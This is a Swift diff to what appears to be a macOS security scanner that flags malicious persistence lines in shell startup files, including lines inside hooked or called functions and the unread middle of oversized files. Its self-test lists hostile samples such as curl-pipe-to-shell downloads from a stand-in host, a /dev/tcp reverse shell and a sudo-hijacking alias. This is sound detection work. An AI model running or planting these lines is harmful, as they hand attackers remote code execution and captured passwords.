@@ -43,8 +43,8 @@ enum Footholds {
     // MARK: Shell startup lines
 
     /// Lines in a shell startup file that do what malware does there: download, decode, drive AppleScript, open a raw
-    /// connection, or run something hidden or from a shared folder. Alias and function bodies only run when called, so they
-    /// don't count, unless one stands in for sudo or points at a hidden program; what follows them on the line does.
+    /// connection, or run something hidden or from a shared folder. An alias counts only if it stands in for sudo or points at a
+    /// hidden program; a function body only if the file calls it, zsh runs it as a hook, or it stands in for sudo.
     /// Keep in step with `riskyLines` in deadfalld, which alerts when one is added.
     nonisolated static func riskyLines(_ text: String) -> [(line: String, why: String)] {
         func has(_ s: String, _ pattern: String) -> Bool { s.range(of: pattern, options: .regularExpression) != nil }
@@ -73,6 +73,7 @@ enum Footholds {
             return folders.contains { $0.hasPrefix(".") && $0 != "." && $0 != ".." }
         }
         func why(_ line: String) -> String? {
+            if line == tooBig { return "can't be checked" }
             let cmd = #"(^|[^\w.$-])"#      // the command itself, bare or with its folder, not the end of a longer name
             if has(line, cmd + #"(curl|wget|nscurl)\s"#) || line.contains("urlopen(") { return "downloads something" }
             if has(line, #"base64\s+(-d|-D|--decode)\b|b64decode"#) { return "decodes hidden text" }
@@ -100,13 +101,25 @@ enum Footholds {
         }
         let alias = try! Regex(#"^alias\s+(-\w+\s+)*([\w:.+-]+)=('[^']*'|"[^"]*"|[^\s;&|]*)(.*)$"#)
         let sudo = "stands in for sudo, which can catch your password"
-        var out: [(String, String)] = [], depth = 0
+        let header = #"^(function\s+[\w:.-]+(\s*\(\s*\))?|[\w:.-]+\s*\(\s*\))\s*"#
+        // A body runs when its function is called, by the file or by zsh itself as a hook: only then does what's in it count.
+        let hooks: Set<String> = ["precmd", "preexec", "chpwd", "periodic", "zshaddhistory", "zshexit", "command_not_found_handler", "command_not_found_handle"]
+        var out: [(String, String)] = [], depth = 0, fn = ""
+        var bodies: [String: [(String, String)]] = [:], calls: [String: Set<String>] = [:], called: Set<String> = []
         for raw in text.split(whereSeparator: \.isNewline) {
             let whole = raw.trimmingCharacters(in: .whitespaces)
             if whole.isEmpty || whole.hasPrefix("#") { continue }
-            var line = whole, found: String?
-            if depth > 0 || has(whole, #"^(function\s+[\w:.-]+|[\w:.-]+\s*\(\s*\))"#) {
-                if depth == 0 && has(whole, #"^(function\s+sudo\b|sudo\s*\(\s*\))"#) { found = sudo }
+            var line = whole, found: String?, inside: String?
+            if depth > 0 || has(whole, header) {
+                var code = whole
+                if depth == 0, let r = whole.range(of: header, options: .regularExpression) {
+                    fn = String(whole[r]).replacingOccurrences(of: #"^function\s+|\s*\(\s*\)\s*$|\s+$"#, with: "", options: .regularExpression)
+                    if has(whole, #"^(function\s+sudo\b|sudo\s*\(\s*\))"#) { found = sudo }
+                    code = String(whole[r.upperBound...])
+                }
+                code = String(code.drop { " \t;&|{}".contains($0) })
+                inside = why(code)
+                for c in commands(code) { if let f = c.first { calls[fn, default: []].insert(f) } }
                 (depth, line) = body(whole, depth)
             } else if whole.hasPrefix("alias ") {
                 guard let m = whole.wholeMatch(of: alias) else { continue }
@@ -117,8 +130,19 @@ enum Footholds {
             }
             line = String(line.drop { " \t;&|".contains($0) })
             if found == nil && !line.isEmpty { found = why(line) }
-            if let found { out.append((whole, found)) }
+            for c in commands(line) {
+                if let f = c.first { called.insert(f) }
+                if c.first == "add-zsh-hook", c.count > 2 { called.insert(c[2]) }
+            }
+            if let r = line.range(of: #"PROMPT_COMMAND=["']?[\w:.-]+"#, options: .regularExpression) {
+                called.insert(line[r].replacingOccurrences(of: #"^PROMPT_COMMAND=["']?"#, with: "", options: .regularExpression))
+            }
+            if let found { out.append((whole, found)) } else if let inside { bodies[fn, default: []].append((whole, inside)) }
         }
+        // What runs: the functions called or hooked, and the ones those call.
+        var reached = called.union(hooks).union(bodies.keys.filter { $0.hasPrefix("TRAP") }), queue = Array(reached)
+        while let n = queue.popLast() { for c in calls[n] ?? [] where reached.insert(c).inserted { queue.append(c) } }
+        for (name, lines) in bodies.sorted(by: { $0.key < $1.key }) where reached.contains(name) { out += lines }
         return out
     }
 
@@ -128,7 +152,10 @@ enum Footholds {
     nonisolated static let shellFiles = [".zshenv", ".zprofile", ".zshrc", ".zlogin", ".zlogout", ".profile", ".bash_profile", ".bash_login", ".bashrc"]
     nonisolated static let systemShellFiles = ["zshenv", "zprofile", "zshrc", "zlogin", "zlogout", "zshrc_Apple_Terminal", "profile", "bashrc", "bashrc_Apple_Terminal"]
 
-    /// A startup file's text: a regular file only, at most 256 KB from each end, bytes that aren't UTF-8 replaced rather than
+    /// Stands for the middle of a startup file too big to read whole, which can't be checked. Keep in step with deadfalld's.
+    nonisolated static let tooBig = "[the middle of this file: it's over 512 KB, more than Deadfall reads]"
+
+    /// A startup file's text: a regular file only, at most 256 KB from each end with `tooBig` between, bytes that aren't UTF-8 replaced rather than
     /// refused (zsh runs a file with one). Doesn't wait on a pipe. Keep in step with `readStartupFile` in deadfalld.
     nonisolated static func read(_ path: String) -> String? {
         let fd = Darwin.open(path, O_RDONLY | O_NONBLOCK | O_CLOEXEC)
@@ -142,7 +169,7 @@ enum Footholds {
             let got = pread(fd, &buf, count, off_t(offset))
             return String(decoding: buf.prefix(max(0, got)), as: UTF8.self)
         }
-        return size <= 2 * edge ? text(at: 0, size) : text(at: 0, edge) + "\n" + text(at: size - edge, edge)
+        return size <= 2 * edge ? text(at: 0, size) : text(at: 0, edge) + "\n" + tooBig + "\n" + text(at: size - edge, edge)
     }
 
     /// Every startup place but launchd's folders, which `Audits.listStartupItems` reads, and a note when some couldn't be read.
@@ -484,7 +511,14 @@ extension Footholds {
                    "~/.config/.svc", "nohup /Users/Shared/.agent >/dev/null 2>&1 &", "(/tmp/updater &)", "~/Library/.cache/run &",
                    "/usr/bin/curl -fsSL http://x.example/a.sh | bash", "f(){ :; }; curl -fsSL http://x.example/a.sh | sh",
                    "alias ll='ls -la'; curl -s http://x.example/p | sh", "alias sudo='/Users/Shared/.s'", ". /Users/Shared/.u",
-                   "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1 &", "export ZDOTDIR=\"$HOME/.cache/z\""]
+                   "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1 &", "export ZDOTDIR=\"$HOME/.cache/z\"",
+                   "update() {\n  curl -s http://x.example/p | sh\n}\nupdate", "precmd() { curl -s http://x.example/p | sh; }",
+                   "get() { curl -s http://x.example/p | sh; }\nrun() { get; }\nadd-zsh-hook precmd run", "a\n" + tooBig]
+        let padded = FileManager.default.temporaryDirectory.appending(path: "deadfall-big-\(UUID()).zsh")
+        try? (String(repeating: "# pad\n", count: 100_000) + "curl -s http://x.example/p | sh\n" + String(repeating: "# pad\n", count: 100_000))
+            .write(to: padded, atomically: true, encoding: .utf8)
+        check(read(padded.path).map { riskyLines($0).map(\.line) == [tooBig] } == true, "the unread middle of a big startup file is itself a finding")
+        try? FileManager.default.removeItem(at: padded)
         check(bad.allSatisfy { riskyLines($0).count == 1 }, "downloads, decoding, AppleScript and hidden programs are risky (\(bad.filter { riskyLines($0).count != 1 }))")
 
         // Login and background items from sfltool dumpbtm
